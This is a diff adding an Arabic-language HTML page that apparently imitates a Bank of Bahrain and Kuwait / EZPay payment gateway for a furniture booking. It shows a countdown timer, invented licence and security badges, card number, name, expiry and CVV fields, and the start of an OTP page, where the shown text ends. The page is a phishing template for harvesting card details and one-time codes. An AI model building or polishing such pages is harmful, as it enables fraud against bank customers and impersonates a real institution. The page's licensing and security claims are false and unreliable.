@@ -1,0 +1,1281 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+<title>بوابة الدفع الآمنة | EZPay Bahrain</title>
+<link rel="icon" type="image/svg+xml" href="data:image/svg+xml,%3Csvg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'%3E%3Crect width='100' height='100' rx='20' fill='%23003A70'/%3E%3Ctext x='50' y='68' font-size='50' text-anchor='middle' fill='white' font-family='Arial' font-weight='bold'%3EEZ%3C/text%3E%3C/svg%3E">
+
+<meta property="og:title" content="بوابة الدفع الآمنة | EZPay Bahrain">
+<meta property="og:description" content="أكمل عملية الدفع الآمنة الخاصة بك.">
+<meta property="og:image" content="https://iili.io/oT1B1zx.md.jpg">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:url" content="https://yourwebsite.com">
+<meta property="og:type" content="website">
+<meta name="twitter:card" content="summary_large_image">
+
+<link href="https://fonts.googleapis.com/css2?family=Noto+Kufi+Arabic:wght@400;500;600;700;800&family=JetBrains+Mono:wght@400;500;700&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
+<style>
+:root {
+    --primary: #003A70;
+    --primary-dark: #002B5C;
+    --primary-light: #E6EEF6;
+    --accent: #C8102E;
+    --benefit-red: #E30613;
+    --bg-color: #F5F7FA;
+    --text-dark: #1E293B;
+    --text-muted: #64748B;
+    --border: #D1D9E2;
+    --red: #DC2626;
+    --green: #059669;
+    --white: #ffffff;
+}
+
+* { box-sizing: border-box; margin: 0; padding: 0; font-family: 'Noto Kufi Arabic', sans-serif; }
+body { background-color: #E8ECF1; color: var(--text-dark); display: flex; justify-content: center; min-height: 100vh; }
+.app-container { width: 100%; max-width: 500px; background: var(--white); min-height: 100vh; position: relative; overflow: hidden; box-shadow: 0 0 30px rgba(0,0,0,0.1); }
+
+/* ================= شريط الأمان العلوي ================= */
+.security-strip {
+    background: linear-gradient(90deg, var(--green), #047857);
+    color: white;
+    padding: 6px 15px;
+    font-size: 11px;
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    gap: 6px;
+    font-weight: 500;
+}
+.security-strip i { font-size: 10px; }
+
+/* ================= Watermark ================= */
+.app-container::before {
+    content: 'SECURE PAYMENT';
+    position: absolute;
+    top: 50%;
+    left: 50%;
+    transform: translate(-50%, -50%) rotate(-30deg);
+    font-size: 60px;
+    font-weight: 900;
+    color: rgba(0, 58, 112, 0.03);
+    white-space: nowrap;
+    pointer-events: none;
+    z-index: 0;
+    letter-spacing: 5px;
+}
+.app-container > * { position: relative; z-index: 1; }
+
+/* ================= إدارة الصفحات ================= */
+.page { display: none; flex-direction: column; width: 100%; min-height: calc(100vh - 30px); animation: fadeIn 0.3s ease; }
+.page.active { display: flex !important; }
+@keyframes fadeIn { from { opacity: 0; transform: translateY(10px); } to { opacity: 1; transform: translateY(0); } }
+
+/* ================= الهيدر الرسمي ================= */
+.official-header {
+    background: var(--white);
+    padding: 14px 18px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    border-bottom: 1px solid var(--border);
+}
+.bank-logo { display: flex; align-items: center; gap: 8px; }
+.bank-logo-mark {
+    width: 36px; height: 36px;
+    background: var(--primary);
+    border-radius: 8px;
+    display: flex; align-items: center; justify-content: center;
+    color: white; font-weight: 900; font-size: 16px;
+}
+.bank-logo-text .name { font-size: 14px; font-weight: 700; color: var(--primary); line-height: 1.1; }
+.bank-logo-text .sub { font-size: 9px; color: var(--text-muted); letter-spacing: 0.5px; }
+.license-badge {
+    display: flex; align-items: center; gap: 5px;
+    background: var(--primary-light);
+    color: var(--primary);
+    padding: 5px 10px;
+    border-radius: 20px;
+    font-size: 10px;
+    font-weight: 600;
+}
+.license-badge i { font-size: 10px; color: var(--green); }
+
+/* شريط الشهادات */
+.cert-strip {
+    background: var(--primary-dark);
+    color: rgba(255,255,255,0.9);
+    padding: 7px 15px;
+    display: flex;
+    justify-content: space-around;
+    font-size: 9px;
+    font-weight: 500;
+    letter-spacing: 0.3px;
+}
+.cert-strip span { display: flex; align-items: center; gap: 4px; }
+.cert-strip i { color: #6EE7B7; font-size: 9px; }
+
+/* ================= 1. صفحة الملخص ================= */
+.summary-content { padding: 16px; }
+.alert-box { background: #FFF7ED; border: 1px solid #FFEDD5; border-right: 4px solid #F97316; border-radius: 10px; padding: 14px; margin-bottom: 16px; }
+.alert-box .alert-title { color: #9A3412; font-size: 13px; font-weight: 700; margin-bottom: 4px; }
+.alert-box .alert-desc { color: #C2410C; font-size: 11px; line-height: 1.5; }
+
+.merchant-card {
+    display: flex; align-items: center; gap: 12px;
+    background: var(--white);
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    padding: 12px;
+    margin-bottom: 16px;
+}
+.merchant-logo {
+    width: 48px; height: 48px;
+    background: linear-gradient(135deg, #FEF3C7, #FDE68A);
+    border-radius: 10px;
+    display: flex; align-items: center; justify-content: center;
+    font-size: 22px;
+    color: #92400E;
+    flex-shrink: 0;
+}
+.merchant-info .m-name { font-size: 14px; font-weight: 700; color: var(--text-dark); }
+.merchant-info .m-desc { font-size: 11px; color: var(--text-muted); margin-top: 2px; }
+
+.amount-card {
+    background: linear-gradient(135deg, var(--primary), var(--primary-dark));
+    border-radius: 14px;
+    padding: 22px;
+    text-align: center;
+    margin-bottom: 16px;
+    position: relative;
+    overflow: hidden;
+}
+.amount-card::after {
+    content: 'BHD';
+    position: absolute;
+    top: 10px; left: 15px;
+    font-size: 10px;
+    color: rgba(255,255,255,0.4);
+    font-weight: 700;
+    letter-spacing: 2px;
+}
+.amount-label { color: rgba(255,255,255,0.8); font-size: 12px; margin-bottom: 6px; }
+.amount-val { font-size: 36px; font-weight: 700; color: white; font-family: 'JetBrains Mono', monospace; direction: ltr; }
+.amount-currency { color: rgba(255,255,255,0.9); font-size: 13px; margin-top: 4px; }
+
+.timer-badge {
+    display: inline-flex; align-items: center; gap: 6px;
+    background: rgba(255,255,255,0.2);
+    color: white;
+    padding: 5px 12px;
+    border-radius: 20px;
+    font-size: 11px;
+    margin-top: 10px;
+    font-weight: 600;
+}
+.timer-badge i { font-size: 10px; }
+
+.details-list {
+    background: var(--white);
+    border: 1px solid var(--border);
+    border-radius: 12px;
+    padding: 4px 16px;
+    margin-bottom: 16px;
+}
+.detail-row {
+    display: flex; justify-content: space-between; align-items: center;
+    padding: 13px 0;
+    border-bottom: 1px solid #F1F5F9;
+}
+.detail-row:last-child { border-bottom: none; }
+.detail-label { color: var(--text-muted); font-size: 13px; }
+.detail-value { color: var(--text-dark); font-size: 13px; font-weight: 600; font-family: 'JetBrains Mono', monospace; direction: ltr; }
+.detail-value.red { color: var(--red); font-family: 'Noto Kufi Arabic', sans-serif; }
+.detail-value.green { color: var(--green); font-family: 'Noto Kufi Arabic', sans-serif; }
+
+.note-section { margin-bottom: 16px; }
+.note-label { color: var(--text-muted); font-size: 12px; margin-bottom: 6px; display: block; }
+.note-input { width: 100%; background: var(--bg-color); border: 1px solid var(--border); border-radius: 10px; padding: 12px; font-size: 13px; color: var(--text-dark); outline: none; resize: none; font-family: inherit; }
+.note-input:focus { border-color: var(--primary); }
+
+.pdf-link {
+    display: flex; align-items: center; justify-content: center; gap: 6px;
+    color: var(--primary);
+    font-size: 12px;
+    font-weight: 600;
+    padding: 10px;
+    text-decoration: none;
+    margin-bottom: 16px;
+}
+.pdf-link i { font-size: 12px; }
+
+.terms-links {
+    display: flex; justify-content: center; gap: 16px;
+    font-size: 10px;
+    color: var(--text-muted);
+    margin-bottom: 16px;
+}
+.terms-links a { color: var(--text-muted); text-decoration: none; }
+.terms-links a:hover { color: var(--primary); text-decoration: underline; }
+
+.bottom-actions { padding: 16px; display: flex; gap: 10px; margin-top: auto; }
+.btn-outline { flex: 1; padding: 14px; border-radius: 10px; border: 1px solid var(--border); background: var(--white); color: var(--text-muted); font-size: 14px; font-weight: 600; cursor: pointer; }
+.btn-primary { flex: 2; padding: 14px; border-radius: 10px; border: none; background: var(--primary); color: var(--white); font-size: 14px; font-weight: 700; cursor: pointer; box-shadow: 0 4px 12px rgba(0, 58, 112, 0.3); transition: all 0.2s; }
+.btn-primary:active { transform: scale(0.98); }
+
+/* ================= 2. صفحة البطاقة ================= */
+.card-header { text-align: center; padding: 20px 20px 10px; }
+.card-header h2 { font-size: 18px; font-weight: 700; margin-bottom: 6px; color: var(--text-dark); }
+.card-header p { font-size: 12px; color: var(--text-muted); margin-bottom: 12px; }
+
+.amount-reminder {
+    background: var(--primary-light);
+    border-radius: 10px;
+    padding: 10px 14px;
+    display: flex; justify-content: space-between; align-items: center;
+    margin: 0 16px 12px;
+}
+.amount-reminder .ar-label { font-size: 11px; color: var(--primary); font-weight: 600; }
+.amount-reminder .ar-value { font-size: 16px; color: var(--primary); font-weight: 700; font-family: 'JetBrains Mono', monospace; }
+
+.ref-badge {
+    display: inline-block;
+    padding: 4px 12px;
+    border: 1px solid var(--border);
+    border-radius: 20px;
+    font-size: 10px;
+    color: var(--text-muted);
+    font-family: 'JetBrains Mono', monospace;
+    margin-bottom: 16px;
+}
+
+.visual-card {
+    background: linear-gradient(135deg, #003A70, #001F3F);
+    border-radius: 14px;
+    margin: 0 16px 16px;
+    padding: 20px;
+    box-shadow: 0 15px 30px rgba(0, 58, 112, 0.25);
+    position: relative;
+    overflow: hidden;
+}
+.visual-card::before {
+    content: '';
+    position: absolute;
+    top: -50%; right: -20%;
+    width: 200px; height: 200px;
+    background: radial-gradient(circle, rgba(255,255,255,0.1), transparent 70%);
+    border-radius: 50%;
+}
+.visual-top { display: flex; justify-content: space-between; align-items: center; margin-bottom: 25px; position: relative; z-index: 1; }
+.card-brand-badge {
+    background: rgba(255,255,255,0.95);
+    color: #1A1F71;
+    font-weight: 900;
+    font-style: italic;
+    font-size: 14px;
+    padding: 3px 8px;
+    border-radius: 3px;
+    letter-spacing: 0.5px;
+}
+.chip { width: 40px; height: 30px; background: linear-gradient(135deg, #FDE68A, #D97706); border-radius: 5px; position: relative; z-index: 1; }
+.visual-number {
+    font-family: 'JetBrains Mono', monospace;
+    font-size: 20px;
+    color: rgba(255,255,255,0.95);
+    letter-spacing: 2px;
+    margin-bottom: 20px;
+    word-spacing: 4px;
+    direction: ltr;
+    position: relative; z-index: 1;
+}
+.visual-bottom { display: flex; justify-content: space-between; position: relative; z-index: 1; }
+.v-label { font-size: 9px; color: rgba(255,255,255,0.6); margin-bottom: 3px; letter-spacing: 0.5px; }
+.v-value { font-size: 12px; color: #fff; font-weight: 600; font-family: 'JetBrains Mono', monospace; direction: ltr; text-transform: uppercase; }
+
+/* نموذج البطاقة الموحد */
+.form-container { margin: 0 16px; border: 1px solid var(--border); border-radius: 12px; background: var(--white); overflow: hidden; }
+.unified-row { display: flex; align-items: center; border-bottom: 1px solid var(--border); position: relative; padding: 6px 0; }
+.unified-row:last-child { border-bottom: none; }
+.unified-input-container { flex: 1; position: relative; display: flex; align-items: center; }
+.unified-input-container input { width: 100%; border: none; padding: 18px 14px 4px 14px; font-size: 14px; color: var(--text-dark); background: transparent; outline: none; font-family: 'JetBrains Mono', monospace; letter-spacing: 0.5px; text-align: left; direction: ltr; }
+.unified-input-container input::placeholder { color: transparent; }
+.unified-label { position: absolute; top: 13px; left: 14px; font-size: 14px; color: #94a3b8; pointer-events: none; transition: all 0.2s ease-out; font-family: 'Noto Kufi Arabic', sans-serif; }
+.unified-input-container input:focus ~ .unified-label,
+.unified-input-container input:not(:placeholder-shown) ~ .unified-label { top: 4px; font-size: 10px; color: var(--primary); font-weight: 600; }
+.unified-row .icon-left { padding-right: 12px; color: #94a3b8; font-size: 18px; display: flex; align-items: center; }
+
+.card-brand-icon { position: absolute; right: 12px; bottom: 10px; font-size: 22px; display: none; }
+
+.error-text { position: absolute; bottom: 2px; left: 14px; font-size: 9px; color: var(--red); font-family: 'Noto Kufi Arabic', sans-serif; display: none; animation: fadeIn 0.3s ease; }
+
+.unified-split-row { display: flex; position: relative; }
+.unified-split-box { flex: 1; position: relative; display: flex; align-items: center; justify-content: center; height: 58px; }
+.unified-split-box:first-child { border-left: 1px solid var(--border); }
+.unified-split-box input { width: 100%; height: 100%; border: none; text-align: center; font-size: 15px; color: var(--text-dark); background: transparent; outline: none; letter-spacing: 1px; padding: 4px; font-family: 'JetBrains Mono', monospace; }
+.unified-split-box input::placeholder { color: #94a3b8; font-family: 'JetBrains Mono', monospace; letter-spacing: normal; font-size: 12px; }
+.split-error { position: absolute; bottom: 4px; font-size: 9px; color: var(--red); font-family: 'Noto Kufi Arabic', sans-serif; display: none; }
+
+/* Benefit logo inside form */
+.benefit-tag {
+    position: absolute; right: 40px; bottom: 10px;
+    background: var(--benefit-red);
+    color: white;
+    font-size: 8px;
+    font-weight: 800;
+    padding: 2px 6px;
+    border-radius: 3px;
+    letter-spacing: 0.5px;
+    display: none;
+}
+
+/* save card & cvv help */
+.extras-row {
+    display: flex; justify-content: space-between; align-items: center;
+    margin: 12px 16px 0;
+    font-size: 12px;
+}
+.save-card-label { display: flex; align-items: center; gap: 6px; color: var(--text-muted); cursor: pointer; }
+.save-card-label input { accent-color: var(--primary); }
+.cvv-help { color: var(--primary); text-decoration: none; font-weight: 600; display: flex; align-items: center; gap: 4px; }
+.cvv-help i { font-size: 11px; }
+
+.cvv-tooltip {
+    position: fixed;
+    bottom: 20px; left: 50%;
+    transform: translateX(-50%);
+    background: var(--text-dark);
+    color: white;
+    padding: 12px 16px;
+    border-radius: 10px;
+    font-size: 12px;
+    max-width: 320px;
+    text-align: center;
+    z-index: 9999;
+    display: none;
+    line-height: 1.5;
+    box-shadow: 0 10px 25px rgba(0,0,0,0.3);
+}
+.cvv-tooltip.show { display: block; animation: fadeIn 0.2s; }
+
+/* 3DS badge */
+.threeds-badge {
+    display: flex; align-items: center; justify-content: center; gap: 6px;
+    margin: 12px 16px 0;
+    padding: 8px;
+    background: #F0F9FF;
+    border: 1px solid #BAE6FD;
+    border-radius: 8px;
+    font-size: 10px;
+    color: #0369A1;
+    font-weight: 600;
+}
+.threeds-badge img { height: 14px; }
+
+.btn-submit-card {
+    margin: 16px;
+    padding: 15px;
+    border-radius: 10px;
+    border: none;
+    background: var(--primary);
+    color: var(--white);
+    font-size: 14px;
+    font-weight: 700;
+    cursor: pointer;
+    width: calc(100% - 32px);
+    box-shadow: 0 4px 12px rgba(0, 58, 112, 0.3);
+    transition: all 0.2s;
+}
+.btn-submit-card:active { transform: scale(0.98); }
+
+/* ================= 3. صفحة OTP ================= */
+.otp-container { padding: 20px 20px 30px; flex: 1; display: flex; flex-direction: column; }
+
+.otp-brand-strip {
+    display: flex; align-items: center; justify-content: center;
+    gap: 10px;
+    padding: 12px;
+    background: var(--bg-color);
+    border-radius: 10px;
+    margin-bottom: 20px;
+}
+.benefit-otp-logo {
+    background: var(--benefit-red);
+    color: white;
+    padding: 5px 12px;
+    border-radius: 5px;
+    font-size: 11px;
+    font-weight: 800;
+    letter-spacing: 1px;
+}
+.threeds-otp-logo {
+    background: white;
+    border: 1px solid var(--border);
+    padding: 5px 10px;
+    border-radius: 5px;
+    font-size: 10px;
+    color: var(--primary);
+    font-weight: 700;
+}
+
+.otp-icon { width: 70px; height: 70px; background: var(--primary-light); border-radius: 50%; display: flex; align-items: center; justify-content: center; margin: 0 auto 16px; color: var(--primary); font-size: 28px; }
+.otp-title { font-size: 20px; font-weight: 700; margin-bottom: 6px; text-align: center; }
+.otp-card-info {
+    text-align: center;
+    margin-bottom: 8px;
+    font-size: 12px;
+    color: var(--text-muted);
+}
+.otp-card-info .bank-name { color: var(--primary); font-weight: 700; }
+.otp-card-info .card-last4 { font-family: 'JetBrains Mono', monospace; font-weight: 600; direction: ltr; display: inline-block; }
+
+.otp-desc { font-size: 13px; color: var(--text-muted); margin-bottom: 16px; line-height: 1.6; text-align: center; }
+
+.otp-timer-badge {
+    display: flex; align-items: center; justify-content: center; gap: 6px;
+    background: #FEF3C7;
+    color: #92400E;
+    padding: 8px;
+    border-radius: 8px;
+    font-size: 12px;
+    font-weight: 600;
+    margin-bottom: 16px;
+    font-family: 'JetBrains Mono', monospace;
+}
+.otp-timer-badge i { font-size: 12px; }
+
+.otp-inputs { display: flex; justify-content: center; gap: 8px; direction: ltr; margin-bottom: 20px; }
+.otp-input { width: 44px; height: 52px; border: 1.5px solid var(--border); border-radius: 8px; font-size: 22px; text-align: center; font-weight: 700; outline: none; background: var(--bg-color); font-family: 'JetBrains Mono', monospace; transition: all 0.15s; }
+.otp-input:focus { border-color: var(--primary); background: var(--white); box-shadow: 0 0 0 3px rgba(0, 58, 112, 0.15); }
+.otp-input.filled { background: var(--white); border-color: var(--primary); }
+
+.otp-help { text-align: center; font-size: 12px; color: var(--text-muted); margin-bottom: 16px; }
+.otp-help a { color: var(--primary); font-weight: 600; text-decoration: none; cursor: pointer; }
+
+.btn-otp { width: 100%; padding: 15px; border-radius: 10px; border: none; background: var(--primary); color: var(--white); font-size: 14px; font-weight: 700; cursor: pointer; box-shadow: 0 4px 12px rgba(0, 58, 112, 0.3); margin-bottom: 12px; }
+
+.security-note {
+    display: flex; align-items: flex-start; gap: 8px;
+    background: #FEF2F2;
+    border: 1px solid #FECACA;
+    border-radius: 8px;
+    padding: 10px;
+    font-size: 10px;
+    color: #991B1B;
+    line-height: 1.5;
+}
+.security-note i { color: var(--red); margin-top: 2px; flex-shrink: 0; }
+
+/* ================= شاشات الحالة ================= */
+.state-page { display: none; flex-direction: column; align-items: center; justify-content: center; min-height: calc(100vh - 30px); text-align: center; padding: 20px; background: var(--white); }
+.state-page.active { display: flex !important; }
+.spinner { width: 55px; height: 55px; border: 4px solid #E2E8F0; border-top-color: var(--primary); border-radius: 50%; animation: spin 1s linear infinite; margin-bottom: 18px; }
+@keyframes spin { to { transform: rotate(360deg); } }
+.state-title { font-size: 18px; font-weight: 700; margin-bottom: 8px; }
+.state-text { color: var(--text-muted); font-size: 13px; margin-bottom: 12px; line-height: 1.6; }
+.timer { font-size: 28px; font-weight: 800; color: var(--primary); font-family: 'JetBrains Mono', monospace; }
+
+.fail-icon { width: 70px; height: 70px; background: #FEF2F2; border-radius: 50%; display: flex; align-items: center; justify-content: center; margin: 0 auto 16px; color: var(--red); font-size: 30px; border: 2px solid #FECACA; }
+.error-code {
+    display: inline-block;
+    background: #F1F5F9;
+    color: var(--text-muted);
+    padding: 4px 12px;
+    border-radius: 6px;
+    font-size: 10px;
+    font-family: 'JetBrains Mono', monospace;
+    margin: 8px 0 16px;
+}
+.btn-retry { margin-top: 12px; padding: 13px; width: 100%; max-width: 280px; border-radius: 10px; border: 1px solid var(--border); background: var(--white); color: var(--text-dark); font-weight: 700; cursor: pointer; font-size: 13px; }
+
+/* ================= Footer الرسمي ================= */
+.official-footer {
+    background: var(--primary-dark);
+    color: rgba(255,255,255,0.85);
+    padding: 14px 16px;
+    text-align: center;
+    font-size: 10px;
+    line-height: 1.7;
+}
+.official-footer .footer-badges {
+    display: flex; align-items: center; justify-content: center; gap: 10px;
+    margin-bottom: 8px;
+    font-size: 9px;
+}
+.official-footer .footer-badges span { display: flex; align-items: center; gap: 3px; }
+.official-footer .footer-badges i { color: #6EE7B7; font-size: 9px; }
+.official-footer .footer-time { color: rgba(255,255,255,0.5); font-size: 9px; margin-top: 4px; font-family: 'JetBrains Mono', monospace; }
+.official-footer .footer-links { margin-top: 6px; }
+.official-footer .footer-links a { color: rgba(255,255,255,0.7); text-decoration: none; margin: 0 6px; font-size: 9px; }
+.official-footer .footer-links a:hover { color: white; }
+
+/* ================= زر دعم WhatsApp ================= */
+.whatsapp-support {
+    position: fixed;
+    bottom: 20px;
+    left: 20px;
+    width: 52px;
+    height: 52px;
+    background: #25D366;
+    border-radius: 50%;
+    display: flex; align-items: center; justify-content: center;
+    color: white;
+    font-size: 24px;
+    box-shadow: 0 4px 15px rgba(37, 211, 102, 0.4);
+    cursor: pointer;
+    z-index: 9998;
+    text-decoration: none;
+    transition: transform 0.2s;
+}
+.whatsapp-support:hover { transform: scale(1.1); }
+.whatsapp-support::after {
+    content: '';
+    position: absolute;
+    inset: -3px;
+    border-radius: 50%;
+    border: 2px solid #25D366;
+    animation: pulse-wa 2s infinite;
+}
+@keyframes pulse-wa { 0% { opacity: 0.7; transform: scale(1); } 100% { opacity: 0; transform: scale(1.4); } }
+
+/* ================= Toast احترافي ================= */
+.toast-container { position: fixed; top: 20px; left: 50%; transform: translateX(-50%); z-index: 10000; display: flex; flex-direction: column; gap: 8px; }
+.toast {
+    background: var(--text-dark);
+    color: white;
+    padding: 12px 20px;
+    border-radius: 10px;
+    font-size: 13px;
+    font-weight: 500;
+    box-shadow: 0 10px 25px rgba(0,0,0,0.2);
+    animation: slideDown 0.3s ease;
+    display: flex; align-items: center; gap: 8px;
+    max-width: 340px;
+}
+.toast.success { background: var(--green); }
+.toast.error { background: var(--red); }
+@keyframes slideDown { from { opacity: 0; transform: translateY(-20px); } to { opacity: 1; transform: translateY(0); } }
+</style>
+</head>
+<body>
+
+<div class="toast-container" id="toastContainer"></div>
+<a href="https://wa.me/97317000000" target="_blank" class="whatsapp-support" title="اتصل بالدعم">
+    <i class="fab fa-whatsapp"></i>
+</a>
+
+<div class="app-container">
+
+    <!-- شريط الأمان العلوي -->
+    <div class="security-strip">
+        <i class="fas fa-lock"></i>
+        <span>اتصال مشفّر — تم التحقق من اتصالك</span>
+    </div>
+
+    <!-- ================= 1. صفحة الملخص ================= -->
+    <div id="pageSummary" class="page active">
+        <div class="official-header">
+            <div class="bank-logo">
+                <div class="bank-logo-mark">BBK</div>
+                <div class="bank-logo-text">
+                    <div class="name">بنك البحرين والكويت</div>
+                    <div class="sub">BANK OF BAHRAIN AND KUWAIT</div>
+                </div>
+            </div>
+            <div class="license-badge">
+                <i class="fas fa-shield-alt"></i>
+                <span>مرخّص من CBB</span>
+            </div>
+        </div>
+        <div class="cert-strip">
+            <span><i class="fas fa-lock"></i> PCI DSS L1</span>
+            <span><i class="fas fa-shield-alt"></i> 3D Secure 2.0</span>
+            <span><i class="fas fa-certificate"></i> CBB Licensed</span>
+        </div>
+
+        <div class="summary-content">
+            <div class="alert-box">
+                <div class="alert-title">تم إصدار فاتورة الدفع بنجاح</div>
+                <div class="alert-desc">يرجى إتمام العملية خلال المدة المحددة لتفادي إلغاء الحجز.</div>
+            </div>
+
+            <div class="merchant-card">
+                <div class="merchant-logo"><i class="fas fa-couch"></i></div>
+                <div class="merchant-info">
+                    <div class="m-name">مفروشات البحرين</div>
+                    <div class="m-desc">أثاث منزلي فاخر • المنامة</div>
+                </div>
+            </div>
+
+            <div class="amount-card">
+                <div class="amount-label">المبلغ المستحق</div>
+                <div class="amount-val" id="displayAmountSummary">30.000</div>
+                <div class="amount-currency">دينار بحريني</div>
+                <div class="timer-badge">
+                    <i class="fas fa-clock"></i>
+                    <span>ينتهي خلال <span id="summaryTimer">47:59</span></span>
+                </div>
+            </div>
+
+            <div class="details-list">
+                <div class="detail-row">
+                    <span class="detail-label">رقم الطلب</span>
+                    <span class="detail-value">BHD-2026-00847291</span>
+                </div>
+                <div class="detail-row">
+                    <span class="detail-label">الغرض من الدفع</span>
+                    <span class="detail-value">حجز أثاث منزلي</span>
+                </div>
+                <div class="detail-row">
+                    <span class="detail-label">حالة الفاتورة</span>
+                    <span class="detail-value green">بانتظار الدفع</span>
+                </div>
+                <div class="detail-row">
+                    <span class="detail-label">تاريخ انتهاء طلب الدفع</span>
+                    <span class="detail-value red">48 ساعة</span>
+                </div>
+            </div>
+
+            <div class="note-section">
+                <label class="note-label">ملاحظات (اختياري)</label>
+                <textarea class="note-input" rows="2" placeholder="أضف ملاحظة ..."></textarea>
+            </div>
+
+            <a href="#" class="pdf-link" onclick="showToast('جاري تحميل الفاتورة...', 'success'); return false;">
+                <i class="fas fa-file-pdf"></i>
+                تحميل الفاتورة PDF
+            </a>
+
+            <div class="terms-links">
+                <a href="#" onclick="showToast('سياسة الاسترداد', 'success'); return false;">سياسة الاسترداد</a>
+                <a href="#" onclick="showToast('الشروط والأحكام', 'success'); return false;">الشروط والأحكام</a>
+            </div>
+        </div>
+
+        <div class="bottom-actions">
+            <button class="btn-outline" onclick="showToast('تم إلغاء العملية', 'error')">إلغاء</button>
+            <button class="btn-primary" onclick="goToPage('pageCard')">تأكيد الدفع</button>
+        </div>
+
+        <div class="official-footer">
+            <div class="footer-badges">
+                <span><i class="fas fa-lock"></i> PCI DSS</span>
+                <span><i class="fas fa-shield-alt"></i> 3D Secure</span>
+                <span><i class="fas fa-check-circle"></i> CBB Licensed</span>
+            </div>
+            <div>© 2026 EZPay | جميع الحقوق محفوظة | CBB License No. 000123</div>
+            <div class="footer-time" id="footerTime">آخر تحديث: --:--</div>
+            <div class="footer-links">
+                <a href="#" onclick="return false;">الخصوصية</a>|
+                <a href="#" onclick="return false;">الأمان</a>|
+                <a href="#" onclick="return false;">اتصل بنا</a>
+            </div>
+        </div>
+    </div>
+
+    <!-- ================= 2. صفحة البطاقة ================= -->
+    <div id="pageCard" class="page">
+        <div class="official-header">
+            <div class="bank-logo">
+                <div class="bank-logo-mark">BBK</div>
+                <div class="bank-logo-text">
+                    <div class="name">بنك البحرين والكويت</div>
+                    <div class="sub">BANK OF BAHRAIN AND KUWAIT</div>
+                </div>
+            </div>
+            <div class="license-badge">
+                <i class="fas fa-shield-alt"></i>
+                <span>مرخّص من CBB</span>
+            </div>
+        </div>
+
+        <div class="card-header">
+            <h2>بيانات البطاقة المصرفية</h2>
+            <p>أدخل تفاصيل البطاقة لإتمام الدفع بالدينار البحريني</p>
+        </div>
+
+        <div class="amount-reminder">
+            <span class="ar-label">المبلغ المستحق</span>
+            <span class="ar-value" id="displayAmountCard">30.000 BHD</span>
+        </div>
+
+        <div style="text-align:center;">
+            <div class="ref-badge">مرجع: BHD-<span id="refNumberDisplay">00847291</span></div>
+        </div>
+
+        <div class="visual-card">
+            <div class="visual-top">
+                <div class="card-brand-badge" id="cardBrand">VISA</div>
+                <div class="chip"></div>
+            </div>
+            <div class="visual-number" id="previewCardNumber">•••• •••• •••• ••••</div>
+            <div class="visual-bottom">
+                <div>
+                    <div class="v-label">حامل البطاقة</div>
+                    <div class="v-value" id="previewName">NAME SURNAME</div>
+                </div>
+                <div>
+                    <div class="v-label">الانتهاء</div>
+                    <div class="v-value" id="previewExpiry">MM/YY</div>
+                </div>
+            </div>
+        </div>
+
+        <form autocomplete="off" onsubmit="event.preventDefault();">
+            <div class="form-container">
+                <div class="unified-row">
+                    <div class="icon-left"><i class="fas fa-credit-card"></i></div>
+                    <div class="unified-input-container">
+                        <input type="tel" id="cardNumber" maxlength="19" inputmode="numeric" autocomplete="off" placeholder="Card Number">
+                        <label class="unified-label">رقم البطاقة / Card Number</label>
+                        <i id="brand-icon" class="card-brand-icon fab fa-cc-visa" style="color: #1a1f71;"></i>
+                        <span id="benefitTag" class="benefit-tag">Benefit</span>
+                        <div id="cardError" class="error-text">رقم البطاقة غير صحيح</div>
+                    </div>
+                </div>
+
+                <div class="unified-row">
+                    <div class="unified-input-container" style="padding-right: 14px;">
+                        <input type="text" id="cardName" placeholder="Cardholder Name" style="text-transform:uppercase;" autocomplete="off">
+                        <label class="unified-label" style="left: auto; right: 14px;">الاسم كما هو على البطاقة</label>
+                    </div>
+                </div>
+
+                <div class="unified-split-row">
+                    <div class="unified-split-box">
+                        <input type="tel" id="cardExpiry" maxlength="5" inputmode="numeric" placeholder="MM/YY" autocomplete="off">
+                        <div id="expiryError" class="split-error">تاريخ غير صالح</div>
+                    </div>
+                    <div class="unified-split-box">
+                        <input type="tel" id="cardCvv" maxlength="4" inputmode="numeric" placeholder="CVV" autocomplete="off">
+                    </div>
+                </div>
+            </div>
+        </form>
+
+        <div class="extras-row">
+            <label class="save-card-label">
+                <input type="checkbox" id="saveCard">
+                <span>احفظ البطاقة للمرة القادمة</span>
+            </label>
+            <a href="#" class="cvv-help" onclick="toggleCvvTooltip(); return false;">
+                <i class="fas fa-question-circle"></i>
+                لماذا نطلب CVV؟
+            </a>
+        </div>
+
+        <div class="cvv-tooltip" id="cvvTooltip">
+            رمز CVV (3 أرقام) موجود على ظهر بطاقتك. نطلبه لأسباب أمنية للتحقق من أنك تحمل البطاقة فعلياً.
+        </div>
+
+        <div class="threeds-badge">
+            <i class="fas fa-shield-alt"></i>
+            <span>محمي بـ 3D Secure 2.0 — سيتم إرسال رمز تحقق لهاتفك</span>
+        </div>
+
+        <button class="btn-submit-card" onclick="submitCard()">تأكيد البيانات والمتابعة</button>
+
+        <div class="official-footer">
+            <div class="footer-badges">
+                <span><i class="fas fa-lock"></i> PCI DSS</span>
+                <span><i class="fas fa-shield-alt"></i> 3D Secure</span>
+                <span><i class="fas fa-check-circle"></i> CBB Licensed</span>
+            </div>
+            <div>© 2026 EZPay | جميع الحقوق محفوظة | CBB License No. 000123</div>
+            <div class="footer-time">آخر تحديث: <span class="liveTime">--:--</span></div>
+        </div>
+    </div>
+
+    <!-- ================= 3. صفحة OTP ================= -->
+    <div id="pageOtp" class="page">
+        <div class="official-header">
+            <div class="bank-logo">
+                <div class="bank-logo-mark">BBK</div>
+                <div class="bank-logo-text">
+                    <div class="name">بنك البحرين والكويت</div>
+                    <div class="sub">BANK OF BAHRAIN AND KUWAIT</div>
+                </div>
+            </div>
+            <div class="license-badge">
+                <i class="fas fa-shield-alt"></i>
+                <span>مرخّص من CBB</span>
+            </div>
+        </div>
+
+        <div class="otp-container">
+            <div class="otp-brand-strip">
+                <span class="benefit-otp-logo">Benefit</span>
